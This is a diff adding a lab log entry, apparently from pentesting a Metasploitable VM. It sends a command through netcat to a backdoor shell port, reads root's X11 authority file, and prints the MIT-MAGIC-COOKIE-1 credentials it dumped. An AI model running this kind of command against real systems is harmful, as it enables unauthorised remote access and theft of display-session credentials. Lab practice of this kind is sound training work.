@@ -1,0 +1,9 @@
+Command: printf "HOME=/root xauth list\n" | nc 192.168.100.227 1524
+Output:
+metasploitable.localdomain:1  MIT-MAGIC-COOKIE-1  4c0b5b67969132bfff1f8a225574d666
+metasploitable/unix:1  MIT-MAGIC-COOKIE-1  4c0b5b67969132bfff1f8a225574d666
+metasploitable.localdomain:2  MIT-MAGIC-COOKIE-1  4c0b5b67969132bfff1f8a225574d666
+metasploitable/unix:2  MIT-MAGIC-COOKIE-1  4c0b5b67969132bfff1f8a225574d666
+metasploitable.localdomain:0  MIT-MAGIC-COOKIE-1  4c0b5b67969132bfff1f8a225574d666
+metasploitable/unix:0  MIT-MAGIC-COOKIE-1  4c0b5b67969132bfff1f8a225574d666
+Notes: command had to set HOME=/root; otherwise xauth refused to open the authority database.
